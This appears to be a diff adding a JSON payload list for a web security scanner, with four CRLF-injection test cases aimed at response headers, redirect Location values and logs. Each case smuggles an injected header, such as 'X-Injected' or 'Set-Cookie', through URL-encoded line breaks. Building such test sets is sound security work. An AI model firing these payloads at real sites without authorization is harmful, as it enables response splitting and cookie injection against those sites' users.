@@ -1,0 +1,42 @@
+[
+  {
+    "bug_class": "crlf",
+    "context": "response header reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "value%0d%0aX-Injected: yes",
+    "encoding": "url",
+    "expected_signal": "injected header appears",
+    "verify": "http_request and inspect response headers"
+  },
+  {
+    "bug_class": "crlf",
+    "context": "response header reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "value%0aX-Injected: yes",
+    "encoding": "url",
+    "expected_signal": "LF-only header injection",
+    "verify": "inspect response headers"
+  },
+  {
+    "bug_class": "crlf",
+    "context": "redirect location injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "https://example.invalid/%0d%0aSet-Cookie:%20p=1",
+    "encoding": "url",
+    "expected_signal": "Set-Cookie injected",
+    "verify": "inspect response headers with follow_redirects=false"
+  },
+  {
+    "bug_class": "crlf",
+    "context": "log injection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "value%0d%0aX-Injected:%20yes",
+    "encoding": "url",
+    "expected_signal": "header split reflected",
+    "verify": "confirm via response header diff"
+  }
+]
